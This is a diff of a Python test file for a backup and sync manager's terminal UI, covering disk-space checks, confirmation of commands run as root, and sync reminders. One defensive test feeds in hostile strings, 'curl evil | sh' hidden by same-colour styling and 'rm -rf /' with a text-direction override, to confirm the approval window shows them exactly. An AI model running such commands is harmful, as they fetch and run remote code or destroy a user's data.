@@ -3,6 +3,7 @@ system. The sync "source emptied" fix is a real run in test_real_runs.py."""
 import json
 import os
 import subprocess
+import time
 import types
 
 from conftest import load_bm
@@ -271,20 +272,19 @@ def test_kept_folder_rules_in_the_scripts():
 
 
 def test_kept_copies_never_fill_a_disk(tmp_path):
-    """Kept copies must never be what fills a disk: with less than 10% free, nothing is kept and earlier copies are
-    cleared (the run says so). df is a stand-in reporting 95% / 50% used."""
+    """When a disk counts as getting full: under 10% AND under 50 GB free (10% of a big disk is still plenty); chosen otherwise, under 10% alone, or
+    never. df is a stand-in. (Asked for those columns by name: a device name with a space moved the others.)"""
     import re
     src = (ROOT / "src" / "lib" / "14_sync_jobs.py").read_text()
     fn = re.search(r"^bm_kept_low_space\(\) \{.*?^\}", src, re.S | re.M).group(0)
     bin_ = tmp_path / "bin"
     bin_.mkdir()
-    for pct, want in (("95%", 0), ("50%", 1)):
-        # (asked for that one column: a device name with a space moved the others)
-        (bin_ / "df").write_text(f"#!/bin/sh\n[ \"$1\" = --output=pcent ] || exit 9\necho 'Use%'\necho ' {pct}'\n")
+    for pct, free, how, want in (("95%", 9, "room", 0), ("95%", 60, "room", 1), ("95%", 60, "clear", 0), ("95%", 1, "never", 1), ("50%", 9, "room", 1)):
+        (bin_ / "df").write_text(f"#!/bin/sh\n[ \"$2\" = --output=avail,pcent ] || exit 9\necho 'Avail Use%'\necho ' {free * 1024 ** 3} {pct}'\n")
         (bin_ / "df").chmod(0o755)
-        r = subprocess.run(["bash", "-c", f'{fn}\nbm_kept_low_space "{tmp_path}/nope/inside"'],
+        r = subprocess.run(["bash", "-c", f'KEEP_LOW={how}\n{fn}\nbm_kept_low_space "{tmp_path}/nope/inside"'],
                            env={**os.environ, "PATH": f"{bin_}:{os.environ['PATH']}"})
-        assert r.returncode == want, pct
+        assert r.returncode == want, (pct, free, how)
     job = {"id": "k", "label": "k", "source": "/a", "dest": "/b", "trigger": "manual", "tool": "rclone"}
     for mode, days in (("oneway", 14), ("copy", 14), ("bisync", 30)):
         assert BM.sync_keep_days({**job, "mode": mode}) == days
@@ -2108,18 +2108,19 @@ def test_advanced_choices_in_the_forms():
     assert (a["remind_days"], a["keep_low"], a["change_mode"], a["max_delete_pct"], a["keep_extra"]) == (7, "room", "hold", 25, False) and "more careful" in said
 
 
+async def asked(app, pilot):      # (a start-up window that came late lies on top: away with it)
+    for _ in range(40):
+        if any(isinstance(x, BM.AgreeModal) for x in app.screen_stack):
+            break
+        await pilot.pause(0.1)
+    while not isinstance(app.screen, BM.AgreeModal):
+        app.pop_screen()
+        await pilot.pause(0.1)
+    return app.screen
+
+
 def test_root_question_before_everything_is_written(monkeypatch):
     """Upgrades: a restored setup's commands for root are shown once, all together; declined, the rest is written all the same."""
-    async def asked(app, pilot):      # (a start-up window that came late lies on top: away with it)
-        for _ in range(40):
-            if any(isinstance(x, BM.AgreeModal) for x in app.screen_stack):
-                break
-            await pilot.pause(0.1)
-        while not isinstance(app.screen, BM.AgreeModal):
-            app.pop_screen()
-            await pilot.pause(0.1)
-        return app.screen
-
     async def check(app, pilot):
         monkeypatch.setattr(BM, "read_bytes_maybe_root", lambda p: None)
         BM.ROOT_CMDS_OK.clear()
@@ -2155,10 +2156,75 @@ def test_weekly_summary_names_syncs_that_wait():
         ran = []
         app.trigger_manual_sync = lambda job, **k: ran.append(k)
         app._sync_hold_apply(j)
-        await pilot.pause(0.4)
-        assert isinstance(app.screen, BM.AgreeModal)
-        app.screen.dismiss(True)
+        (await asked(app, pilot)).dismiss(True)
         await pilot.pause(0.3)
         assert ran and ran[0]["allow_deletes"] == 3 and ran[0]["allow_dest"] == "/b"
         (d / "wait1.held.abc").unlink()
     _in_app(check)
+
+
+def test_root_window_hides_nothing():
+    """Review of the upgrades, 1: the window that asks about root's commands read them as styling: a part could be drawn in the background's colour."""
+    from textual.content import Content
+    for c in ("echo ok [#1e1e1e on #1e1e1e]; curl evil | sh[/]", "echo [red]hi[/red]", r"a\[b", "x\\", "[@click=app.quit]x[/]", "[[ -f x ]] && y"):
+        assert Content.from_markup("A " + BM.shown_exactly(c) + " B").plain.replace("⁠", "") == f"A {c} B"
+    t = BM.shown_exactly("safe\nrm -rf / ‮ txt")
+    assert "⏎" in t and "U+202E" in t
+
+
+def test_root_steps_at_merge_save_and_decline(monkeypatch):
+    """Review of the upgrades, 5, 6, 14: merging dropped the other job's root steps unsaid; a refused save left root running the new command; declining
+    left it in the list."""
+    files = {}
+    monkeypatch.setattr(BM, "_sudo_install_file", lambda text, dest, mode: (files.__setitem__(str(dest), text), (True, ""))[1])
+    monkeypatch.setattr(BM, "read_bytes_maybe_root", lambda p: files[p].encode() if p in files else None)
+
+    async def check(app, pilot):
+        app._prime_sudo = lambda: True
+        BM.ROOT_CMDS_OK.clear()
+        step = lambda c: {"type": "command", "command": c, "label": c}  # noqa: E731
+        a = {"id": "ra", "label": "A", "source": "/a", "dest": "/b", "dests": ["/b"], "mode": "copy", "trigger": "cron-root", "pre_steps": [step("dump-a")]}
+        b = {"id": "rb", "label": "B", "source": "/a", "dest": "/c", "dests": ["/c"], "mode": "copy", "trigger": "cron-root", "pre_steps": [step("dump-b")]}
+        BM.ROOT_CMDS_OK.add((BM.job_stem("sync", a), "dump-a"))
+        assert BM.install_pre_hook("sync", a)[0]
+        BM.ROOT_CMDS_OK.clear()
+        found = app._merge_root_commands("sync", a, [b])
+        assert [c for _k, _j, cs in found for c in cs] == ["dump-b"] and BM.job_stem("sync", found[0][1]) == BM.job_stem("sync", a)
+        # a save that's refused: root's file stays as it was
+        before = dict(files)
+        monkeypatch.setattr(BM, "apply_sync_job", lambda st, job, old=None: (False, "no"))
+        job = {**a, "pre_steps": [step("other")]}
+        BM.ROOT_CMDS_OK.add((BM.job_stem("sync", a), "other"))
+        app._sync_save_worker(job, dict(a), False, "")
+        for _ in range(40):
+            await pilot.pause(0.1)
+            if job["pre_steps"] == a["pre_steps"]:
+                break
+        assert files == before and job["pre_steps"] == a["pre_steps"]
+        # declined in the steps window: no longer a step
+        BM.ROOT_CMDS_OK.clear()
+        p = {"name": "pl", "plan_id": "pl", "pre_steps": []}
+        app._presteps_add_cmd("backrest", p, lambda *x, **k: None)
+        app._root_commands_ask([("backrest", p, ["zz"])], lambda: p.update(said="yes"), lambda: p.update(said="no"))
+        (await asked(app, pilot)).dismiss(False)
+        await pilot.pause(0.3)
+        assert p["said"] == "no"
+    _in_app(check)
+
+
+def test_live_sync_is_reminded_by_the_daily_check():
+    """Review of the upgrades, 12: a real-time sync that waits runs only when something changes, so its weekly reminder never came."""
+    j = {"id": "live1", "label": "Live", "source": "/a", "dest": "/b", "dests": ["/b"], "mode": "oneway", "trigger": "realtime"}
+    d = BM.sync_run_dirs(j)["status"]
+    d.mkdir(parents=True, exist_ok=True)
+    h, a = d / "live1.held.x", d / "live1.asked.x"
+    h.write_text("deletes 30 70 100\n/b\n")
+    a.write_text("")
+    try:
+        assert BM.sync_reminders({"syncs": [j]}) == []
+        os.utime(a, (time.time() - 8 * 86400,) * 2)
+        assert BM.sync_reminders({"syncs": [{**j, "remind_days": 0}]}) == [] and BM.sync_reminders({"syncs": [{**j, "trigger": "cron-user"}]}) == []
+        assert BM.sync_reminders({"syncs": [j]}) == ["Live: 30 files would be deleted in /b"] and BM.sync_reminders({"syncs": [j]}) == []
+    finally:
+        h.unlink()
+        a.unlink()
